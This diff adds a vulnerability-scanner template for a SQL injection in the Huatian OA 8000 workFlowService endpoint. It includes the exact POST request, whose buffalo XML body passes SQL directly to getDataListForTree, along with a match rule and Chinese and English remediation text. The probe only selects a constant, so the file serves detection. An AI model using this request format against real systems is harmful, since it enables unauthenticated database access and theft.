@@ -1,0 +1,60 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-huatian-workflowservice-sqli
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: "/OAapp/bfapp/buffalo/workFlowService"
+    Headers: "Content-Type: text/xml"
+    PostData: "<buffalo-call>
+<method>getDataListForTree</method>
+<string>select 'ts7f3a9c2e8b1d4p6'</string>
+</buffalo-call>"
+    AdditionalParams: ''
+    Remark: "buffalo 协议把 string 参数作为 SQL 执行，探测版仅 select 字符串常量"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      ts7f3a9c2e8b1d4p6
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '9.1'
+Fingerprint: 华天动力OA8000
+Lang:
+  - java
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 华天动力OA workFlowService SQL注入漏洞
+    Description: |
+      华天动力 OA 8000 版 /OAapp/bfapp/buffalo/workFlowService 采用 buffalo 协议，getDataListForTree 方法的 string 参数被直接作为 SQL 执行。
+      判定依据：探测版仅执行 select '标记'（只读），响应回显标记即证明注入成立。
+      已知边界：buffalo 服务关闭或修复后不命中。
+    Solution: |
+      对方法参数做 SQL 白名单校验；限制 workFlowService 的外部访问。
+  en:
+    Name: Huatian OA workFlowService SQL Injection
+    Description: |
+      The buffalo-protocol endpoint workFlowService passes the string parameter of getDataListForTree directly to the database. Detection: the probe selects a read-only constant and requires the marker in the response.
+      Known limits: closed or patched services do not hit.
+    Solution: |
+      Whitelist SQL parameters; restrict external access to workFlowService.
